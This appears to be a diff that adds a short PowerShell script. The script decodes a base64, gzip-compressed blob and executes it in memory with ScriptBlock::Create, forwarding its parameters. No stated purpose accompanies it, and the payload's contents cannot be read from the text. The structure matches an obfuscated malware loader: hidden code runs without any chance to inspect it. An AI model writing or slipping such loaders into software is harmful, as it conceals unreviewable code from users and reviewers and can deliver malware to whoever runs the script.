@@ -1,0 +1,11 @@
+#Requires -Version 5.1
+param(
+    [switch]$Silent
+)
+$__IDQH_ROOT__=$PSScriptRoot
+$__b=[Convert]::FromBase64String('H4sIAAAAAAACCo1Wa0/bShD97l8xcl1hQ2zotypVpIaEFLiUpEl6UYWQu9gTvGSz6+6ugYib/361fsXmWT45ZB5nZs458QeYEB0lqIAwBkxEhMGQqkjIGNyZJtcMOzCZH3ZgQDiRaw9iVEst0jASEoHyGB+CWwULylBZH0ALYILEEBc18qgwEWJpghRZIFsHMMU7lIpeM4Q7SiDjlCtNGAurrDwhVZ8Cy0qJJCvXAgC4VPdUR8mVM6MMubY8y3KOpBSyH2kq+ETiAiXyCKEH9kyL1LYcU+lUQQ9OBeX+hOgEnDA8Gf44Dqfj8TwMwX4Jqm3RBbg+FxrcOSpdZPpnVKMkrChTlPY8eMzR6USKe7C/U6UovwHzbb6VbhVpWxvLcmKqzFLj70QuUb4JLDB5YZVQQHoNTLtshWmKK3GH/onG1Zvx4I+EjDAHeKsEPxZimcf1YCD4HUo9F/6pEhz8E55menx9i5EG91JpSfnNVbUL8AdilUpUynJSw6uB4Bq5NgfZ34X+t1/h8GQ2GE+H4Y+fR7N5eDwe/xP++wl2939zLdfwCBL/ZFSi28LhfYENRKYguKEHj5vffCXijGGAD6mQ2hy4StwJ9s0lA6KI3PG+2JaT6cXnc3EoVtCDc7z3S/SztdK4Cub4oIOf89HnIx6JmPIb11kQptCwK0oI58hM+a+uXerC7kD1OJkfNj4VCrE9y9FE3qAu0jxrISQSA92JEqAc6rLVmZySgodEYZsRyO+6Z+NB/6w/mQz7877JzVPep2ejpuEoRIJryjOETdFzITIeQw++ofYHCWVxwZJnyeAPqcRIC7kGf0SZRgk2SVN/1wa/IT8oVMnWg6rRfzAS8ohESbXxYtq8e3E+NaRPJRCMMsbOyQrBLmPsOustAWwLeo0+5u/FARv966EqM7PBn2KUSTP7OwNeJCjx+Xj1mGFQLy/Ih/Lxz9ZxmlZqt5I3VvtpUx+9uJs5aM2yvV51zY1RcB5VfhcMRMZ13vWg2ktNndJHm/u6kFSjf0EkNx5mn4v6x6Bl+8X2oGhKOXxscvQjuFGC0RLjKrkDW73Uz+XvSWA3BsQHquEgt6HcPjAu8PfgwHIIk0ji9fY/W13R+CEXVjl1rStJ7qEHl6XST8bBiDK86nanSOI+Y0b6eXJNuk4dnNtCZQlX3a5xCK+oek2WxtCcdqoXCElv7L9U5zVZeuATHoObozTRq9zgdl51yR2veaqBSNcvOXsTE/hDVJpykvM3B146/RNSFRAQWq7d7PZ8hzlVXlliq0wHtg7stbT8hIUl+8aZTjMNdvFiEnfh6aLthjxaPNnbK+YCZAob4N/v1S+4Belf9WwysepZKe8lZbV7DQXHoHztitsDlMJylQdum+/lB8hS84oVE41GORvrf3n3TNvACQAA')
+$__m=New-Object IO.MemoryStream(,$__b)
+$__g=New-Object IO.Compression.GZipStream($__m,[IO.Compression.CompressionMode]::Decompress)
+$__r=New-Object IO.StreamReader($__g,[Text.Encoding]::UTF8)
+$__s=$__r.ReadToEnd();$__r.Dispose();$__g.Dispose();$__m.Dispose()
+& ([ScriptBlock]::Create($__s)) @PSBoundParameters
